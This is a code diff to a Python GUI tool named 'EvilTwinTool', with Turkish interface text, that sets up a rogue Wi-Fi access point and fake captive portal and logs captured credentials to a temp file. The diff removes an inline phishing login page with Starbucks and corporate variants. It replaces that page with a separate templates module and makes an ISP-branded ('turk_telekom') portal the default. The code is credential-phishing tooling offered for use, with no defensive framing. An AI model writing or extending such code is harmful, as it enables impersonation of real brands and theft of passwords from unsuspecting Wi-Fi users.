@@ -14,6 +14,8 @@ import threading
 import time
 import http.server
 
+import portals
+
 CREDS_FILE = "/tmp/evil_twin_creds.txt"
 
 ASCII_CRYPTON = r"""
@@ -121,9 +123,9 @@ class EvilTwinTool:
             self.entries[key] = e
 
         ttk.Label(f, text="Fake Portal Şablonu:").grid(row=5, column=0, sticky="w", padx=10, pady=4)
-        self.portal_var = tk.StringVar(value="generic")
+        self.portal_var = tk.StringVar(value="turk_telekom")
         cb = ttk.Combobox(f, textvariable=self.portal_var, state="readonly", width=27,
-                          values=["generic", "starbucks_wifi", "corporate"])
+                          values=[portals.TEMPLATE_LABELS[k] for k in portals.TEMPLATE_ORDER])
         cb.grid(row=5, column=1, pady=4, sticky="w")
 
         btns = ttk.Frame(f)
@@ -378,33 +380,10 @@ bind-interfaces
             self.log(f"Portal hatası (port 80 meşgul olabilir): {e}")
 
     def _get_portal_html(self, template):
-        templates = {
-            "generic": ("🔐 WiFi Giriş", "Devam etmek için giriş yapın"),
-            "starbucks_wifi": ("☕ Starbucks WiFi", "Ücretsiz WiFi için giriş yapın"),
-            "corporate": ("🏢 Şirket Ağı", "Kurumsal kimlik doğrulama gerekli"),
-        }
-        title, subtitle = templates.get(template, templates["generic"])
-        return f"""<!DOCTYPE html>
-<html><head><meta charset="utf-8">
-<title>{title}</title>
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<style>
-body {{ font-family: Arial; background:#f5f5f5; display:flex; justify-content:center;
-       align-items:center; height:100vh; margin:0; }}
-.card {{ background:#fff; padding:40px; border-radius:12px;
-         box-shadow:0 4px 12px rgba(0,0,0,.15); width:320px; text-align:center; }}
-input {{ width:100%; padding:12px; margin:8px 0; border:1px solid #ddd;
-         border-radius:6px; box-sizing:border-box; }}
-button {{ width:100%; padding:12px; background:#0078d7; color:#fff;
-          border:none; border-radius:6px; font-size:16px; cursor:pointer; }}
-</style></head>
-<body><div class="card">
-<h2>{title}</h2><p>{subtitle}</p>
-<form method="POST" action="/login">
-<input name="email" placeholder="E-posta / Telefon" required>
-<input name="password" type="password" placeholder="Şifre" required>
-<button>Bağlan</button>
-</form></div></body></html>"""
+        # Combobox'ta etiket seçilir; etiket -> şablon anahtarı çevirisi yapılır
+        label_to_key = {v: k for k, v in portals.TEMPLATE_LABELS.items()}
+        template = label_to_key.get(template, template)
+        return portals.get_portal_html(template)
 
     def _save_cred(self, text):
         self.creds_box.configure(state="normal")
